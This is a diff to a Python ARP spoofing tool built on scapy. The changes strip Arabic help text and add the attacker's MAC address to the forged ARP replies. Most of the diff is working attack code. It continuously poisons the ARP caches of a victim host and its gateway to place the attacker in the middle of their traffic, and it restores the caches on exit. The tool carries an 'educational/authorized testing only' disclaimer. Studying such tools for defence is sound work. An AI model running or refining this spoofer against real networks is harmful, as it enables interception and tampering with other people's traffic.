@@ -3,8 +3,6 @@
 """
 ARP Spoofer Tool
 ================
-أداة اختراق ARP Spoofing لأغراض تعليمية واختبار الاختراق الأخلاقي.
-
 A professional ARP Spoofing tool for educational and ethical penetration testing purposes.
 
 ⚠️  DISCLAIMER: For educational/authorized testing purposes only.
@@ -56,13 +54,13 @@ def get_arguments():
         epilog="Example: sudo python3 arp_spoofer.py -t 192.168.1.10 -r 192.168.1.1 -i eth0",
     )
     parser.add_argument("-t", "--target", dest="target_ip", required=True,
-                        help="Victim IP address / عنوان IP الضحية")
+                        help="Victim IP address")
     parser.add_argument("-r", "--router", dest="gateway_ip", required=True,
-                        help="Gateway/Router IP address / عنوان IP للبوابة")
+                        help="Gateway/Router IP address")
     parser.add_argument("-i", "--interface", dest="interface", default=None,
-                        help="Network interface (e.g., eth0, wlan0) / واجهة الشبكة")
+                        help="Network interface (e.g., eth0, wlan0)")
     parser.add_argument("-d", "--delay", dest="delay", type=float, default=2.0,
-                        help="Delay between packets in seconds (default: 2) / التأخير بين الحزم")
+                        help="Delay between packets in seconds (default: 2)")
     return parser.parse_args()
 
 
@@ -92,13 +90,14 @@ def get_mac(ip, retries=3):
 # ============================================================
 # ARP Spoofing / تسميم ARP
 # ============================================================
-def spoof(target_ip, spoof_ip, target_mac):
+def spoof(target_ip, spoof_ip, target_mac, attacker_mac):
     """
     Send a spoofed ARP response to the target.
     إرسال رد ARP مزيف للهدف.
     """
     # op=2 means ARP Reply / op=2 تعني رد ARP
-    packet = ARP(op=2, pdst=target_ip, hwdst=target_mac, psrc=spoof_ip)
+    # hwsrc = attacker's MAC (fixes the scapy warning)
+    packet = ARP(op=2, pdst=target_ip, hwdst=target_mac, psrc=spoof_ip, hwsrc=attacker_mac)
     send(packet, verbose=False)
 
 
@@ -125,7 +124,7 @@ def restore(destination_ip, source_ip, destination_mac, source_mac):
 # ============================================================
 def signal_handler(sig, frame):
     """Handle Ctrl+C gracefully / التعامل مع Ctrl+C بسلاسة."""
-    log.info("Interrupt received. Cleaning up... / تم استلام الإشارة، جارٍ التنظيف...")
+    log.info("Interrupt received. Cleaning up...")
     sys.exit(0)
 
 
@@ -144,6 +143,14 @@ def main():
     if args.interface:
         conf.iface = args.interface
         log.info(f"Using interface: {args.interface}")
+
+    # Get attacker MAC address / الحصول على عنوان MAC الخاص بالمهاجم
+    try:
+        attacker_mac = get_if_hwaddr(conf.iface)
+        log.info(f"Attacker MAC: {attacker_mac}")
+    except Exception as e:
+        log.error(f"Failed to get attacker MAC address: {e}")
+        sys.exit(1)
 
     # Resolve MAC addresses / استخراج عناوين MAC
     log.info(f"Resolving MAC for target: {target_ip}")
@@ -170,16 +177,16 @@ def main():
     sent_packets = 0
     try:
         while True:
-            spoof(target_ip, gateway_ip, target_mac)
-            spoof(gateway_ip, target_ip, gateway_mac)
+            spoof(target_ip, gateway_ip, target_mac, attacker_mac)
+            spoof(gateway_ip, target_ip, gateway_mac, attacker_mac)
             sent_packets += 2
             log.info(f"[+] Packets sent: {sent_packets} | Target: {target_ip} <-> Gateway: {gateway_ip}")
             time.sleep(delay)
     except KeyboardInterrupt:
-        log.info("Restoring ARP tables... / جارٍ استعادة جداول ARP...")
+        log.info("Restoring ARP tables...")
         restore(target_ip, gateway_ip, target_mac, gateway_mac)
         restore(gateway_ip, target_ip, gateway_mac, target_mac)
-        log.info("ARP tables restored. Exiting. / تم استعادة الجداول والخروج.")
+        log.info("ARP tables restored. Exiting.")
     except Exception as e:
         log.error(f"Unexpected error: {e}")
         restore(target_ip, gateway_ip, target_mac, gateway_mac)
